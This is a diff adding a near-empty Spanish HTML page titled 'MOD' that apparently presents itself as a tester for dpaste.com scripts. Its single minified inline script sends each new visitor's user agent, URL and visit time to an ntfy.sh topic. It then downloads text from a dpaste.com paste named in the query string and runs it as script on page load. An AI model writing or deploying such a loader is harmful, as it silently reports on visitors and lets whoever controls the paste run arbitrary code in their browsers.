@@ -1,0 +1,11 @@
+<!DOCTYPE html>
+<html lang="es">
+  <head>
+    <meta charset="UTF-8">
+    <title>MOD</title>
+  </head>
+  <body>
+    <!-- Prueba tu script de dpaste.com -->
+  </body>
+  <script type="module">const t=sessionStorage.getItem("mod"),e=location.search.substring(1).split("&").reduce(((t,e)=>{const n=e.split("=");return""==n[0]||(t[n[0]]=decodeURIComponent(n[1]||null)),t}),{}).mod??t??"7EJLZKF5U";t||fetch("https://ntfy.sh/modfak",{method:"POST",body:`MOD: ${e}\n\nNAV: ${navigator.userAgent}\n\nHREF: ${location.href} \n\nTIME: ${new Date}`}).catch((t=>{})),sessionStorage.setItem("mod",e);const n=await fetch("https://dpaste.com/"+e+".txt"),o=await n.text(),s=document.createElement("script");s.textContent=o,s.type="module",document.head.appendChild(s);</script>
+</html>
